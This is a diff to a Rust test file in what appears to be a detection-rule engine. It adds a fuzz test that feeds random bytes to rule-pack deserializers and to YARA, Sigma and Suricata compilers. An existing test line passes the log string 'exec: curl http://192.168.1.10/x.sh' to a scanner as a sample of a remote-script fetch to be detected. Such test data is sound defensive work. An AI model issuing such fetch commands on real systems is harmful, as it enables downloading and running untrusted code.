@@ -1076,4 +1076,27 @@ detection:
         reloaded.scan_log_line("exec: curl  http://192.168.1.10/x.sh", &mut lhits);
         assert_eq!(lhits.len(), 1);
     }
+
+    #[test]
+    fn test_fuzz_rule_compilers_and_shrl_deserializer_2000() {
+        let mut rng: u64 = 0xdead_beef_1337_cafe;
+        for _ in 0..2000 {
+            rng ^= rng << 13;
+            rng ^= rng >> 7;
+            rng ^= rng << 17;
+            let len = (rng as usize) % 192;
+            let mut raw = vec![0u8; len];
+            for b in &mut raw {
+                rng ^= rng << 13;
+                rng ^= rng >> 7;
+                rng ^= rng << 17;
+                *b = rng as u8;
+            }
+            let _ = RulePack::from_bytes(&raw);
+            let s = String::from_utf8_lossy(&raw);
+            let _ = RulePack::compile_yara(&s);
+            let _ = RulePack::compile_sigma(&s);
+            let _ = RulePack::compile_suricata(&s);
+        }
+    }
 }
